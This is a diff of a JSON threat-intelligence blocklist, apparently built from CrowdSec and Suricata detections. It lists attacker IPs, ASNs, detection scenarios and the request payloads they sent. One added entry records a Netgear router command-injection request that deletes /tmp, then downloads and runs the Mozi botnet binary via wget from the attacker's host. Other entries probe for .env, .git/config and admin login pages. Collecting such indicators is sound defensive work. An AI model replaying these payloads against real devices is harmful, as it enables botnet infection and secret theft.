@@ -1,5 +1,5 @@
 {
-  "generated_at": "2026-12-17T01:00:00Z",
+  "generated_at": "2026-12-17T13:00:00Z",
   "ttl_days": 7,
   "scope": "crowdsec",
   "counts": {
@@ -8,73 +8,6 @@
     "v6": 0
   },
   "items": [
-    {
-      "ip": "199.165.159.193",
-      "family": "v4",
-      "first_seen": "2026-12-10T09:00:00Z",
-      "last_seen": "2026-12-10T09:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "22168",
-      "asn_name": "SHADOWSERVER-FOUNDATION - The Shadowserver Foundation, Inc.",
-      "asn_prefix": "199.165.159.0/24",
-      "payloads": [
-        "GET /remote/logincheck"
-      ]
-    },
-    {
-      "ip": "65.49.1.172",
-      "family": "v4",
-      "first_seen": "2026-12-10T05:00:00Z",
-      "last_seen": "2026-12-10T05:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "6939",
-      "asn_name": "HURRICANE - Hurricane Electric LLC",
-      "asn_prefix": "65.49.0.0/17",
-      "payloads": [
-        "GET /remote/logincheck"
-      ]
-    },
-    {
-      "ip": "216.180.246.88",
-      "family": "v4",
-      "first_seen": "2026-12-10T05:00:00Z",
-      "last_seen": "2026-12-10T05:00:00Z",
-      "scenarios": [
-        "crowdsec/http-admin-interface-probing",
-        "crowdsec/http-probing",
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "396982",
-      "asn_name": "GOOGLE-CLOUD-PLATFORM - Google LLC",
-      "asn_prefix": "216.180.246.0/24",
-      "payloads": [
-        "GET /admin/index.html",
-        "GET /+CSCOE+/logon.html",
-        "GET /remote/login",
-        "GET /",
-        "GET /login",
-        "GET /manage/account/login",
-        "GET /index.html",
-        "GET /cgi-bin/login.cgi",
-        "GET /login.htm",
-        "GET /login.html",
-        "GET /login.jsp",
-        "GET /doc/index.html"
-      ]
-    },
     {
       "ip": "191.237.254.198",
       "family": "v4",
@@ -1153,7 +1086,7 @@
       "ip": "162.243.70.178",
       "family": "v4",
       "first_seen": "2026-12-16T20:00:00Z",
-      "last_seen": "2026-12-17T00:00:00Z",
+      "last_seen": "2026-12-17T04:00:00Z",
       "scenarios": [
         "crowdsec/http-cve-probing"
       ],
@@ -1205,6 +1138,85 @@
       ],
       "payloads": [
         "GET /owa/auth/logon.aspx"
+      ]
+    },
+    {
+      "ip": "66.132.186.193",
+      "family": "v4",
+      "first_seen": "2026-12-17T12:00:00Z",
+      "last_seen": "2026-12-17T12:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.186.0/24",
+      "payloads": [
+        "GET /",
+        "GET /debug/pprof/"
+      ]
+    },
+    {
+      "ip": "119.30.117.79",
+      "family": "v4",
+      "first_seen": "2026-12-17T07:00:00Z",
+      "last_seen": "2026-12-17T07:00:00Z",
+      "scenarios": [
+        "crowdsec/http-cve-probing",
+        "crowdsec/netgear_rce",
+        "suricata/SERVER-WEBAPP Netgear DGN1000 series routers authentication bypass attempt"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "58470",
+      "asn_name": "Mobilink-Peering-AS-PK - IX Peering for Mobilink and Link Direct International.",
+      "asn_prefix": "119.30.117.0/24",
+      "payloads": [
+        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*&wget+http://119.30.117.79:46859/Mozi.m+-O+/tmp/netgear&sh+netgear&curpath=/&currentsetting.htm=1",
+        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://119.30.117.79:46859/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1"
+      ]
+    },
+    {
+      "ip": "56.228.22.212",
+      "family": "v4",
+      "first_seen": "2026-12-17T06:00:00Z",
+      "last_seen": "2026-12-17T06:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-probing",
+        "crowdsec/http-sensitive-files",
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "16509",
+      "asn_name": "AMAZON-02 - Amazon.com, Inc.",
+      "asn_prefix": "56.228.0.0/16",
+      "tags": [
+        "mwl:cloud=\"aws\""
+      ],
+      "payloads": [
+        "GET /info.php",
+        "GET /admin/.env",
+        "GET /administrator/.env",
+        "GET /phpinfo.php",
+        "GET /",
+        "GET /.git/config",
+        "GET /.env",
+        "GET /.env.local",
+        "GET /.env.production",
+        "GET /.env.staging",
+        "GET /.env.development",
+        "GET /.env.test",
+        "GET /.env.remote",
+        "GET /.env.bak",
+        "GET /.env.backup"
       ]
     }
   ]
